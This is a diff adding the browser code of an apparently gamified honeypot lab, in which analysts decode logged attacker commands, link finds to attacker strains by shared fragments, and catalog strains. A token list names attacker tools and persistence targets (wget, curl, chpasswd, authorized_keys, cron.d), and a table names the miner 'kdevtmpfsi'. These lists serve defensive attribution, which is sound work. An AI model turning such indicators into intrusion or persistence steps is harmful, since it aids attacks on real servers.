+    ...(f.others?[el('p',{className:'small'},`${plural(f.others,'other command','other commands')} only looked around.`)]:[]),
+    ...(f.cut?[el('p',{className:'small'},'This visit was very long: only its first part was kept.')]:[]),
+    el('fieldset',{className:'verd'},el('legend',{},'Your verdict'),verdicts),names,notes,el('div',{className:'act'},go,hint));
+  show();check()};
+
+const drawDone=(f,verdict,tags,r)=>{
+  const h=el('h3',{tabIndex:-1},verdict==='noise'?'Dismissed':vis(r.strain.name)+(verdict==='new'?' is in the catalog':' has a new variant'));
+  const same=tags.filter((x,i)=>x===r.rules[i]).length,next=D.finds.find(x=>x.id!==f.id);
+  $('aut').replaceChildren(el('div',{className:'done'},h,
+    ...(verdict==='noise'?[el('p',{},'Finds with this shape will not come back.')]:[bars(tags),
+      el('p',{},'The built-in rules agree with you on ',el('b',{},`${same} of ${tags.length}`),' steps.'),
+      ...tags.map((x,i)=>x===r.rules[i]?null:el('p',{},`Step ${i+1}: you said `,el('b',{},T[x].name),', the rules say ',el('b',{},T[r.rules[i]]?.name||r.rules[i]),'.'))]),
+    next&&el('button',{type:'button',onclick:()=>{const n=D.finds.find(x=>x.id===next.id)||D.finds[0];if(n)open(n.id)}},'Open the next find')));
+  h.focus();
+  if(verdict!=='noise')toast('Autopsy complete','+20 XP. The rest comes when it shows up again.')};
+
+
+/* ---------- decode ---------- */
+const DEC={}; // find id -> {step, layers:[{how,bytes}], open}
+const enc=new TextEncoder(),text=b=>new TextDecoder('latin1').decode(b);
+const readable=b=>b.length>3&&b.filter(c=>c===9||c===10||c===13||(c>=32&&c<127)).length/b.length>.95;
+const show8=b=>readable(b)?vis(text(b)):[...b.slice(0,96)].map(c=>c.toString(16).padStart(2,'0')).join(' ')+(b.length>96?' …':'');
+const longest=(s,re)=>(s.match(re)||[]).sort((a,b)=>b.length-a.length)[0];
+const looksEncoded=s=>{const m=longest(s,/[A-Za-z0-9+/]{24,}={0,2}/g);return !!m&&/[a-z]/.test(m)&&/[A-Z0-9]/.test(m)||/(?:\\x[0-9a-f]{2}){6}|(?:%[0-9a-f]{2}){4}|\b[0-9a-f]{32,}\b/i.test(s)};
+const TOOLS={
+  Base64:b=>{const m=longest(text(b),/[A-Za-z0-9+/]{8,}={0,2}/g);if(!m)throw 0;return Uint8Array.from(atob(m.replace(/=+$/,'').slice(0,m.replace(/=+$/,'').length%4===1?-1:undefined)),c=>c.charCodeAt(0))},
+  Hex:b=>{const s=text(b).replace(/\\x/gi,''),m=longest(s,/(?:[0-9a-f]{2}){6,}/gi);if(!m)throw 0;return Uint8Array.from(m.match(/../g),h=>parseInt(h,16))},
+  URL:b=>{const s=text(b),o=s.replace(/%([0-9a-f]{2})/gi,(_,h)=>String.fromCharCode(parseInt(h,16)));if(o===s)throw 0;return Uint8Array.from(o,c=>c.charCodeAt(0))},
+  Gzip:async b=>{const r=new Blob([b]).stream().pipeThrough(new DecompressionStream('gzip')).getReader(),out=[];let n=0;
+    for(;;){const{done,value}=await r.read();if(done)break;n+=value.length;if(n>65536){r.cancel();throw 0}out.push(...value)}return Uint8Array.from(out)}};
+const bench=(f,i)=>{
+  const st=DEC[f.id+i]??={layers:[{how:'',bytes:enc.encode(f.steps[i])}],open:false,key:0};
+  const box=el('div',{className:'bench'}),msg=el('span',{className:'small',role:'status'});
+  const top=()=>st.layers.at(-1).bytes;
+  const add=(how,bytes)=>{st.layers.push({how,bytes});st.key=0;draw();
+    msg.textContent=readable(bytes)?(looksEncoded(text(bytes))?'Readable, but there is more underneath.':'Readable. Trace can use this text now.'):'Off comes a layer, but it is not text yet.';drawTrace()};
+  const draw=()=>{
+    if(!st.open){box.replaceChildren(el('button',{type:'button',className:'sm',onclick:()=>{st.open=true;draw()}},st.layers.length>1?'Decoded: open the bench':'Decode'));return}
+    const out=el('pre',{className:'out'},st.key?show8(top().map(c=>c^st.key)):show8(top()));
+    const xor=el('input',{type:'range',min:0,max:255,value:st.key,'aria-label':'XOR key'}),lab=el('span',{className:'small'},'XOR key '+st.key),keep=el('button',{type:'button',className:'sm',hidden:!st.key,onclick:()=>add('xor '+st.key,top().map(c=>c^st.key))},'Keep');
+    xor.oninput=()=>{st.key=+xor.value;lab.textContent='XOR key '+st.key;out.textContent=show8(st.key?top().map(c=>c^st.key):top());keep.hidden=!st.key};
+    box.replaceChildren(el('p',{className:'chain'},['logged text',...st.layers.slice(1).map(l=>l.how)].join(' → ')),out,
+      el('div',{className:'tools'},Object.entries(TOOLS).map(([n,fn])=>el('button',{type:'button',className:'sm',onclick:async()=>{try{add(n.toLowerCase(),await fn(top()))}catch{msg.textContent=`${n} does not open this.`}}},n)),
+        el('label',{className:'xor'},lab,xor),keep),
+      el('div',{className:'tools'},st.layers.length>1&&el('button',{type:'button',className:'sm',onclick:()=>{st.layers.pop();st.key=0;draw();drawTrace()}},'Undo'),
+        el('button',{type:'button',className:'sm',onclick:()=>{st.open=false;draw()}},'Close'),msg))};
+  draw();return box};
+
+/* ---------- trace ---------- */
+const COMMON=new Set('alpine postgres ubuntu payload config privileged mounts chroot base64 gunzip docker create chpasswd histfile x86_64 aarch64 cron.d /etc/cron.d crontab busybox authorized_keys .ssh/authorized_keys uname unset pkill mkdir wget http curl -fsSL -rf echo root <KEY> <PASSWORD> ssh-rsa'.toLowerCase().split(' '));
+const CARRY={'198.51.100.9':0,'c4d91a':0,'kdevtmpfsi':31}; // invented: how many other attackers used it
+const ATTACKERS=894;
+let pair=[],links=[],tries={},group={};
+const pieces=()=>[...D.strains.map(s=>({id:s.id,name:s.name,sub:'Strain, '+Object.keys(s.traps).map(trap).join(', '),strain:1,steps:s.steps,traps:Object.keys(s.traps)})),
+  ...D.finds.map(f=>({id:f.id,name:f.title,sub:'Find, '+trap(f.trap),steps:f.steps,traps:[f.trap],find:f}))];
+const lines=p=>p.steps.flatMap((s,i)=>[{s},...(DEC[p.id+i]?.layers.slice(1).filter(l=>readable(l.bytes)).map(l=>({s:text(l.bytes).trim(),dec:l.how}))||[])]);
+const split=s=>s.split(/([\s"'|;&()=,]+|:\/\/|\/(?=[^\s]))/).filter(Boolean);
+const frag=t=>/^[\w.<>-]{3,}$/.test(t);
+const has=(p,t)=>lines(p).some(l=>split(l.s).includes(t));
+const drawTrace=()=>{
+  if(!D)return;
+  const P=pieces();pair=pair.filter(id=>P.some(p=>p.id===id));links=links.filter(l=>[l.a,l.b].every(id=>P.some(p=>p.id===id)));
+  const tied=new Set(links.flatMap(l=>[l.a,l.b])),all=P;
+  // the board holds strains, picked and linked pieces; the other finds wait in a list, or 30 of them would hide everything
+  const loose=all.filter(p=>!p.strain&&!tied.has(p.id)&&!pair.includes(p.id)),S=all.filter(p=>!loose.includes(p));
+  const pick=id=>{pair=pair.includes(id)?pair.filter(x=>x!==id):[...pair.slice(-1),id];drawTrace()};
+  const pos=S.map((_,i)=>{const a=-Math.PI/2+2*Math.PI*(i+.5)/S.length;return[50+36*Math.cos(a),50+36*Math.sin(a)]});
+  const svg=document.createElementNS('http://www.w3.org/2000/svg','svg');svg.setAttribute('viewBox','0 0 100 100');svg.setAttribute('preserveAspectRatio','none');svg.setAttribute('aria-hidden','true');
+  const line=(a,b,c)=>{const[x,y]=[a,b].map(id=>pos[S.findIndex(p=>p.id===id)]),l=document.createElementNS('http://www.w3.org/2000/svg','line');l.setAttribute('x1',x[0]);l.setAttribute('y1',x[1]);l.setAttribute('x2',y[0]);l.setAttribute('y2',y[1]);l.setAttribute('class',c);svg.append(l)};
+  if(pair.length===2&&!links.some(l=>pair.includes(l.a)&&pair.includes(l.b)))line(...pair,'try');links.forEach(l=>line(l.a,l.b,'on'));
+  const had=document.activeElement?.dataset?.p;
+  $('board').replaceChildren(svg,...S.map((p,i)=>{
+    const b=el('button',{type:'button',className:'node'+(p.strain?' strain':'')+(links.some(l=>l.a===p.id||l.b===p.id)?' tied':''),onclick:()=>pick(p.id)},el('b',{},vis(p.name)),el('span',{},p.sub));
+    b.style.left=pos[i][0]+'%';b.style.top=pos[i][1]+'%';b.dataset.p=p.id;b.setAttribute('aria-pressed',String(pair.includes(p.id)));return b}));
+  $('loose').replaceChildren(...loose.map(p=>{const b=el('button',{type:'button',className:'chip',onclick:()=>pick(p.id)},el('span',{},trap(p.find.trap)),el('b',{},vis(p.name)));b.dataset.p=p.id;return b}));
+  $('looseN').textContent=plural(loose.length,'loose find','loose finds');
+  if(had)document.querySelector(`[data-p="${had}"]`)?.focus();
+  drawPair(P);drawLinks(P)};
+const drawPair=P=>{
+  const[a,b]=pair.map(id=>P.find(p=>p.id===id));
+  if(!b){$('pair').replaceChildren(el('p',{className:'note'},a?'Now pick the second piece.':'Pick two pieces you think come from the same hands.'));return}
+  const done=links.find(l=>[l.a,l.b].every(x=>pair.includes(x)));
+  const say=el('p',{className:'say',role:'status'},done?`Linked by ${done.t}.`:'Click the fragment that gives them away.');
+  const test=t=>{
+    const key=[...pair].sort().join(),other=CARRY[t]??0;let kind='none',why;
+    if(!has(a,t)||!has(b,t))why=`Proves nothing: "${vis(t)}" is in only one of the two.`;
+    else if(COMMON.has(t.toLowerCase())||t.length<5)why=`Proves nothing: "${vis(t)}" is common in scripts of every kind.`;
+    else if(other>ATTACKERS/100)why=`Proves nothing: ${other} other attackers out of ${ATTACKERS} use "${vis(t)}".`;
+    else if(other){kind='weak';why=`Weak: ${other} other attackers out of ${ATTACKERS} use "${vis(t)}" too.`}
+    else{kind='holds';why=`Holds: both use "${vis(t)}", and no other attacker does (${ATTACKERS} checked).`}
+    if(done){say.textContent=why;return}
+    tries[key]=(tries[key]||0)+1;
+    if(kind==='holds'){const xp=tries[key]===1?30:10;links.push({a:a.id,b:b.id,t:vis(t)});DEMO.xp+=xp;D.xp+=xp;$('nXP').textContent=D.xp;toast('Trace complete',`${vis(t)} ties them together. +${xp} XP`);drawTrace();document.querySelector('#pair .say').textContent=why;document.querySelector('#pair .say').className='say holds'}
+    else{say.textContent=why;say.className='say '+kind}};
+  const col=p=>{const open_=p.find&&p.steps.findIndex((s,i)=>looksEncoded(s)&&!(DEC[p.id+i]?.layers.length>1));
+    return el('div',{className:'side'},el('h3',{},vis(p.name)),
+      lines(p).map(l=>el('div',{className:'ln'+(l.dec?' dec':'')},l.dec&&el('span',{className:'tag'},'decoded'),split(l.s).map(t=>frag(t)?el('button',{type:'button',className:'fr'+(done&&vis(t)===done.t?' hit':''),onclick:()=>test(t)},vis(t)):vis(t)))),
+      open_>=0&&p.find&&el('button',{type:'button',className:'sm',onclick:()=>{(DEC[p.id+open_]??={layers:[{how:'',bytes:enc.encode(p.steps[open_])}],key:0}).open=true;open(p.id);$('aut').parentElement.scrollIntoView()}},'Part of this is encoded: open the autopsy'))};
+  $('pair').replaceChildren(say,el('div',{className:'sides'},col(a),col(b)))};
+const drawLinks=P=>{
+  const left=new Set(links.flatMap(l=>[l.a,l.b])),out=[];
+  while(left.size){const q=[left.values().next().value],g=[];while(q.length){const x=q.pop();if(!left.delete(x))continue;g.push(x);links.forEach(l=>{if(l.a===x)q.push(l.b);if(l.b===x)q.push(l.a)})}out.push(g)}
+  $('groups').replaceChildren(...out.map(g=>{const id=[...g].sort()[0],inp=el('input',{maxLength:60,autocomplete:'off',placeholder:'Name this group','aria-label':'Group name'});inp.value=group[id]||'';inp.oninput=()=>group[id]=inp.value;
+    const traps=new Set(g.flatMap(x=>P.find(p=>p.id===x).traps));
+    return el('div',{className:'grp'},inp,el('p',{className:'small'},`${g.length} pieces on ${plural(traps.size,'trap','traps')}: ${[...traps].map(trap).join(', ')}`),links.filter(l=>g.includes(l.a)).map(l=>el('p',{className:'small'},'Linked by ',el('b',{},l.t))))}))};
+
+/* ---------- the catalog ---------- */
+const drawCat=()=>{
+  const had=document.activeElement?.closest?.('.st')?.dataset.s;
+  const q=$('find').value.trim().toLowerCase();
+  const list=[...D.strains].sort((a,b)=>a.last<b.last?1:-1).filter(s=>!q||[s.name,s.note,s.source,...s.ips,...Object.keys(s.traps).map(trap),...s.seq.flatMap(x=>[T[x]?.name,T[x]?.mitre])].join('\n').toLowerCase().includes(q));
+  $('cat').replaceChildren(...(list.length?list.map(card):[el('p',{className:'note'},q?'No strain matches.':'No strains yet. Name the first one from a find above.')]));
+  if(had)document.querySelector(`[data-s="${had}"] button`)?.focus()};
+const card=s=>{
+  const box=el('article',{className:'st'});box.dataset.s=s.id;
+  const web=/^https?:\/\//i.test(s.source);
+  box.append(el('h3',{},vis(s.name)),bars(s.seq,true),
+    el('div',{className:'n'},el('b',{},String(s.ipCount)),` ${s.ipCount===1?'IP':'IPs'}, last seen ${when(s.last,false)}`,el('br'),Object.keys(s.traps).map(trap).join(', '),s.variants?`, ${plural(s.variants,'variant','variants')}`:''),
+    el('p',{className:'nt'},vis(s.note)||'No notes yet.'),
+    el('div',{className:'act'},web&&el('a',{href:s.source,target:'_blank',rel:'noopener noreferrer'},'Source'),
+      el('button',{type:'button',className:'sm','aria-label':`Edit ${vis(s.name)}`,onclick:()=>editCard(s,box)},'Edit')));
+  return box};
+const editCard=(s,box)=>{
+  if(edit){document.querySelector('.st input')?.focus();return}
+  edit=s.id;
+  const v={},field=(label,key,tag,max)=>{const id='e_'+key,e=el(tag,{id,maxLength:max,autocomplete:'off'});e.value=s[key];v[key]=e;return el('div',{className:'notes'},el('label',{htmlFor:id},label),e)};
+  const hint=el('span',{className:'small',role:'status'}),save=el('button',{type:'button',className:'pri'},'Save');
+  const close=()=>{edit='';drawCat();document.querySelector(`[data-s="${s.id}"] button`)?.focus()};
+  save.onclick=async()=>{
+    save.disabled=true;
+    const r=await post('api/lab/strain',{id:s.id,name:v.name.value,note:v.note.value,source:v.source.value});
+    save.disabled=false;
+    if(r.error){hint.textContent=r.error;return}
+    Object.assign(s,{name:v.name.value.trim(),note:v.note.value.trim(),source:v.source.value.trim()});close();load()};
+  box.replaceChildren(field('Name','name','input',60),field('Notes','note','textarea',4000),field('Source','source','input',500),
+    el('div',{className:'act'},save,el('button',{type:'button',onclick:close},'Cancel'),hint));
+  v.name.focus()};
+$('find').oninput=()=>{if(D&&!edit)drawCat()};
+
+let tm;const toast=(title,text)=>{$('toast').replaceChildren(el('b',{},vis(title)),el('span',{},vis(text)));$('toast').hidden=false;clearTimeout(tm);tm=setTimeout(()=>$('toast').hidden=true,5000)};
+$('leg').append(...PHASES.map(([,n,c])=>{const i=el('i');i.style.color=i.style.background=`var(${c})`;return el('span',{},i,n)}));
+$('aut').append(el('p',{className:'note'},'Pick a find to open it.'));
+load();
+let soon;const es=new EventSource('api/events');
+es.addEventListener('lab',()=>{clearTimeout(soon);soon=setTimeout(load,400)});
+es.addEventListener('toast',m=>{const t=JSON.parse(m.data);if(t.kind==='lab')toast(t.title,t.text+(t.xp?`. +${t.xp} XP`:''))});
+</script>
+</body>
+</html>
